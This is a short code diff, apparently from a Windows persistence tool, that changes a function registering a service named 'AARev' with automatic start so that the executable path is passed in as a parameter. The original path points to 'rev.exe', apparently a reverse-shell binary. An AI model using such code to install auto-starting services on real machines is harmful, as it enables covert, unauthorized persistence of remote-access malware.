@@ -33,10 +33,10 @@ void modifyService(wchar_t* destFileLocation){
     CloseServiceHandle(schSCManager);
 }
 
-void createService(){
+void createService(char* mbsDestFileLocation){
     SC_HANDLE schSCManager;
     SC_HANDLE schService;
-    char szPath[MAX_PATH] = "\"C:\\Users\\pierr\\Desktop\\rev.exe\"";
+    // char szPath[MAX_PATH] = "\"C:\\Users\\test\\Desktop\\rev.exe\"";
     char szSvcName[256] = "AARev";
 
     // get handle to the scm db
@@ -55,7 +55,7 @@ void createService(){
         SERVICE_WIN32_OWN_PROCESS,
         SERVICE_AUTO_START,
         SERVICE_ERROR_NORMAL,
-        szPath,
+        mbsDestFileLocation,
         NULL,
         NULL,
         NULL,
